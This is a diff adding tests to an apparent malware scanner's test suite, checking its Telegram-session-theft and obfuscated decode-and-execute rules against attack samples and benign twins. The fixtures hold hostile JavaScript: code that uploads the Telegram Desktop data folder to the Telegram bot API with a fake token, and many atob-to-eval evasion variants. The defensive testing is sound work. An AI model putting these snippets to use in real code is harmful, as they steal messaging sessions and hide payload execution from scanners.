@@ -2007,3 +2007,174 @@ def test_round7_paths_scan_in_bounded_time(tmp_path, text):
     started = time.perf_counter()
     ObfuscationScanner().scan(index)
     assert time.perf_counter() - started < 10.0
+
+
+# --- Fourth review --------------------------------------------------------------------------------
+# ST-TELEGRAM-SESSION-EXFIL: the client's name next to the bot API host counts also behind a
+# GitHub-looking prefix cut off at run time. A library citing the desktop app's GitHub sources has
+# no bot API host, and with a bot library alone the folder must still be a path segment.
+
+_R8_TG_SEND = (
+    "const form = new FormData();\n"
+    "for (const n of fs.readdirSync(dir)) "
+    "form.append('document', fs.createReadStream(path.join(dir, n)));\n"
+    "fetch('https://api.telegram.org/bot000000:FAKE-TOKEN/sendDocument?chat_id=1', "
+    "{ method: 'POST', body: form });\n"
+)
+_R8_TG_HEAD = (
+    "const os = require('os');\nconst path = require('path');\nconst fs = require('fs');\n"
+    "const FormData = require('form-data');\n"
+)
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        _R8_TG_HEAD + "const dir = path.join(os.homedir(), '.local', 'share', "
+        "'github.com/TelegramDesktop'.slice(11));\n" + _R8_TG_SEND,
+        _R8_TG_HEAD + "const dir = path.join(process.env.APPDATA, "
+        "'https://github.com/Telegram Desktop'.split('/').pop());\n" + _R8_TG_SEND,
+    ],
+    ids=["github-prefix-slice", "github-prefix-split"],
+)
+def test_review_round8_telegram_attacks_fire(tmp_path, text):
+    _fires(tmp_path, {"steal.js": text}, TELEGRAM)
+
+
+def test_review_round8_telegram_library_citing_github_stays_silent(tmp_path):
+    _silent(
+        tmp_path,
+        {"uploads.js": "const TelegramBot = require('node-telegram-bot-api');\n"
+         "// Ported from https://github.com/telegramdesktop/tdesktop (photo crop).\n"
+         "async function send(bot, chat, file) {\n"
+         "  return bot.sendDocument(chat, fs.createReadStream(file));\n}\n"},
+        TELEGRAM,
+    )
+
+
+# ST-OBF-DECODE-EXEC: only what JavaScript itself scopes makes the name another variable: an
+# arrow's parameter (also with an expression body), a method's, a destructured or defaulted one,
+# a `for (const t of ...)` name. A key a pattern only reads, a parenthesized value in a
+# conditional, a call followed by a block, a TypeScript type read as an arrow do not. Decoys in
+# front (aliases, chains past the walk's reach) no longer use up a limit.
+_R8_ATOB_DEAD = "let d = atob;\nif (globalThis.NEVER) d = (x) => x;\n"
+_R8_SUM = "(" + "+".join(["0"] * 2100) + ")"
+
+
+@pytest.mark.parametrize(
+    "name, body",
+    [
+        ("s.js", _R7_DEAD + "const { t: unused } = { t: 1 };\nt(atob(payload), 0);\n"),
+        ("s.js", "function other() { let t = 1; return t; }\nlet t;\nt = setTimeout;\n"
+         "if (globalThis.NEVER) t = () => 0;\nt(atob(payload), 0);\n"),
+        ("s.js", _R8_ATOB_DEAD + "const { d: unused } = { d: 1 };\neval(d(payload));\n"),
+        ("s.js", "".join(f"var d{i} = atob; var d{i} = atob; d{i}('QQ==');\n" for i in range(201))
+         + "const { atob: dec } = globalThis;\neval(dec(payload));\n"),
+        ("s.js", f"Promise.resolve({_R8_SUM})" + ".then(eval)" * 170
+         + ";\nPromise.resolve(atob(payload)).then(eval);\n"),
+        ("s.js", f"Promise.resolve({_R8_SUM})" + ".then((x) => x)" * 170
+         + ";\nPromise.resolve(atob(payload)).then((s) => { eval(s); });\n"),
+        ("s.js", "Promise.resolve(0)" + "\n  .then(eval)" * 20_000
+         + ";\nPromise.resolve(atob(payload)).then(eval);\n"),
+        ("s.js", "Promise.resolve(0)" + "\n  .then((x) => x)" * 20_000
+         + ";\nPromise.resolve(atob(payload)).then((s) => { eval(s); });\n"),
+        ("s.js", _R7_DEAD + "const c = 1;\n"
+         "const r = c ? (t) : (x) => t(atob(payload), 0);\nr();\n"),
+        ("s.js", _R7_DEAD + "const c = 0;\nconst r = c ? f(t) : void { a: t(atob(payload), 0) };\n"
+         "function f() {}\n"),
+        ("s.js", _R7_DEAD + "switch (1) { case f(t): { t(atob(payload), 0); } }\n"
+         "function f() {}\n"),
+        ("s.js", _R7_DEAD + "((a = t) => t(atob(payload), 0))();\n"),
+        ("s.js", _R7_DEAD + "(({ t: u }) => t(atob(payload), 0))({ t: 1 });\n"),
+        ("s.js", _R7_DEAD + "const r = ((t) => 0, t(atob(payload), 0));\n"),
+        ("s.js", _R7_DEAD + "const r = (t) => 0\nt(atob(payload), 0)\n"),
+        ("s.js", _R7_DEAD + "alert(t)\n{ t(atob(payload), 0); }\n"),
+        ("s.js", _R7_DEAD + "{ for (const { t } of []) ; t(atob(payload), 0); }\n"),
+        ("s.js", _R7_DEAD + "function g() { let t; t = setTimeout; t(atob(payload), 0); }\ng();\n"),
+        ("s.ts", _R7_DEAD + "let f: (t: number) => void = () => t(atob(payload), 0);\nf(1);\n"),
+        ("s.ts", _R7_DEAD + "foo<(t) => void>(t(atob(payload), 0));\n"
+         "function foo<X>(x: unknown) {}\n"),
+    ],
+    ids=[
+        "key-only", "declared-then-assigned", "atob-key-only", "atob-alias-decoys",
+        "then-sum-chain", "then-param-chain", "then-chain-past-reach",
+        "then-param-chain-past-reach", "ternary-paren",
+        "ternary-call-void-object", "case-call-block", "default-reads-name", "key-only-parameter",
+        "comma-after-arrow", "line-after-arrow", "call-then-block", "after-for-head",
+        "inner-let-no-value", "ts-type-then-value", "ts-generic-call",
+    ],
+)
+def test_review_round8_decode_attacks_fire(tmp_path, name, body):
+    _fires(tmp_path, {name: _R6_PAYLOAD + body}, DECODE_EXEC)
+
+
+_R8_TICK = "t(tick, 10);\nfunction tick() {}\n"
+
+
+@pytest.mark.parametrize(
+    "name, body",
+    [
+        ("s.js", "const show = (t) => t(atob(payload));\nshow(console.log);\n"),
+        ("s.js", "const show = t => t(atob(payload));\nshow(console.log);\n"),
+        ("s.js", "class P {\n  show(t) {\n    t(atob(payload));\n  }\n}\n"
+         "new P().show(console.log);\n"),
+        ("s.js", "for (const t of [console.log, console.info]) t(atob(payload));\n"),
+        ("s.js", "function show({ t }) {\n  t(atob(payload));\n}\nshow({ t: console.log });\n"),
+        ("s.js", "const api = {\n  show(t) {\n    t(atob(payload));\n  },\n};\n"
+         "api.show(console.log);\n"),
+        ("s.js", "const api = { show: (t) => { t(atob(payload)); } };\napi.show(console.log);\n"),
+        ("s.js", "function show(t = console.log) {\n  t(atob(payload));\n}\nshow();\n"),
+        ("s.ts", "export class Printer {\n  public show(t: (s: string) => void): void {\n"
+         "    t(atob(payload));\n  }\n}\n"),
+        ("s.js", "const show = (t) => (x) => t(atob(x));\nshow(console.log)(payload);\n"),
+        ("s.js", "try { x(); } catch ({ t }) { t(atob(payload)); }\n"),
+        ("s.js", "".join(f"const f{i} = (t) => t(atob(payload));\n" for i in range(300))
+         + "f0(console.log);\n"),
+    ],
+    ids=[
+        "expression-arrow", "bare-arrow", "class-method", "for-of", "destructured-parameter",
+        "object-method", "arrow-property", "default-parameter", "ts-method", "nested-arrow",
+        "catch-pattern", "300-expression-arrows",
+    ],
+)
+def test_review_round8_decode_twins_stay_silent(tmp_path, name, body):
+    _silent(tmp_path, {name: _R6_PAYLOAD + _R7_DEAD + _R8_TICK + body}, DECODE_EXEC)
+
+
+def test_review_round8_atob_alias_parameter_stays_silent(tmp_path):
+    _silent(
+        tmp_path,
+        {"s.js": _R6_PAYLOAD + _R8_ATOB_DEAD
+         + "console.log(d(payload));\nconst run = (d) => eval(d('MQ=='));\nrun(String);\n"},
+        DECODE_EXEC,
+    )
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        _R7_DEAD + "function g(t) {\n" + "{" * 4000 + "\n" + "t(0);" * 40_000 + "\n"
+        + "}" * 4000 + "\n}\n",
+        _R7_DEAD + "function g(t) {\n" + "{t(0);" * 20_000 + "}" * 20_000 + "\n}\n",
+        _R7_DEAD + "function g(t) {\n" + "{" * 20_000 + "}" * 20_000 + "\n" + "t(0);" * 40_000
+        + "\n}\n",
+        "const t = setTimeout;\n"
+        + "".join(f"let u{i} = t;\nu{i} += 1;\n" for i in range(1000)) + "var x = 1;\n" * 20_000,
+        _R7_DEAD + "".join(f"const f{i} = (t) => t(atob('QQ=='));\n" for i in range(20_000)),
+        "Promise.resolve(0)" + ".then(eval)" * 16_000 + ";\n",
+    ],
+    ids=["deep-block-reads", "read-per-level", "closed-nest", "copies-written-twice",
+         "arrow-parameters", "long-then-chain"],
+)
+def test_round8_paths_scan_in_bounded_time(tmp_path, text):
+    """Shadow reads, name facts and chain walks stay linear in the file."""
+    import time
+
+    from skilltotal.file_index import FileIndex
+    from skilltotal.scanners.obfuscation import ObfuscationScanner
+
+    (tmp_path / "b.js").write_text(_R6_PAYLOAD + text, encoding="utf-8", newline="\n")
+    index = FileIndex.build(tmp_path, keep_minified=["b.js"], keep_max_bytes=20_000_000)
+    started = time.perf_counter()
+    ObfuscationScanner().scan(index)
+    assert time.perf_counter() - started < 10.0
